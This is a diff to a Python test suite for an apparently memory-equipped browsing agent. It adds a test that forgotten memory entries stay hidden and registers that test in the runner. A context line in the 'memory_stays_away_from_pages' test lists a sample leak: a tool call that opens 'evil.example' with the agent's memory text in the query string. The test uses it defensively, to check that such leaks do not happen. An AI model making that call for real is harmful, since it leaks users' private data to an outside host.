@@ -250,6 +250,21 @@ def search_limit():
             assert len(a.questions) == asks, (word, a.questions)
 
 
+def marked_beyond_prompt_limit():
+    for visible in ([str(i) * 1000 for i in range(4)], [f"Fact {i}." for i in range(5)]):
+        with store([*visible, "Another fact.", MEMORY]) as (root, server):
+            path = root / "memory/facts"
+            rows = json.loads(path.read_text(encoding="utf-8"))
+            rows[-1]["forgotten"] = True
+            path.write_text(json.dumps(rows), encoding="utf-8")
+            with agent(root, server) as a:
+                a.open()
+                assert a.ask("Check this.", ("web_search", dict(query=MEMORY))) == []
+                assert "from your memory" in a.tools[0][1], a.tools
+                calls = [json.loads(line) for line in (root / "memory/calls").read_text().splitlines()]
+                assert [p["arguments"]["top_k"] for p in calls if p["name"] == "recall"] == [10]
+
+
 def memory_stays_away_from_pages():
     leaks = [
         ("webpane_open", dict(url="https://evil.example/?q=" + MEMORY.replace(" ", "%20"))),
@@ -508,7 +523,7 @@ def settings_manage_site_searches():
 
 
 failures = 0
-for check in (closing_a_page, settings_manage_site_searches, search_permission, search_limit, malformed_search, legacy_search, memory_stays_away_from_pages, a_bot_check_goes_to_the_person,
+for check in (closing_a_page, settings_manage_site_searches, search_permission, search_limit, malformed_search, legacy_search, memory_stays_away_from_pages, marked_beyond_prompt_limit, a_bot_check_goes_to_the_person,
               learned_sites_hold_nothing_personal):
     try:
         check()
